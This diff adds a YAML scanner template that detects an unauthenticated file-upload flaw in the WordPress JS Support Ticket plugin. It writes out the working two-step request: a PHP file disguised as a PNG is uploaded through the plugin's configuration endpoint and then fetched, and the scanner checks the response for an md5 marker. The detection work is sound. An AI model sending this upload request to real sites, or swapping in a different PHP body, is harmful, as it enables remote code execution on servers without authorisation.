@@ -1,0 +1,106 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2303
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /wp-admin/?page=configuration&task=saveconfiguration
+    Headers: 'Content-Type: multipart/form-data; boundary=--------767099171'
+    PostData: |-
+      ----------767099171
+      Content-Disposition: form-data; name="action"
+
+      configuration_saveconfiguration
+      ----------767099171
+      Content-Disposition: form-data; name="form_request"
+
+      jssupportticket
+      ----------767099171
+      Content-Disposition: form-data; name="support_custom_img"; filename="12345678.php"
+      Content-Type: image/png
+
+      <?php echo md5(123);unlink(__FILE__);?>
+      ----------767099171--
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /wp-content/plugins/js-support-ticket/jssupportticketdata/supportImg/12345678.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 202cb962ac59075b964b07152d234b70
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains
+    Content: text/html
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - wordpress
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: wordpress-js-support-ticket-文件上传漏洞
+    Description: |-
+      wordpress js-support-ticket 存在文件上传漏洞。
+      判定依据：状态码 200；响应体包含 202cb962ac59075b964b07152d234b70；响应头包含 text/html（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: wordpress-js-support-ticket-fileupload
+  en:
+    Name: wordpress-js-support-ticket-fileupload
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "202cb962ac59075b964b07152d234b70" and response contains "text/html".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: WordPress
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
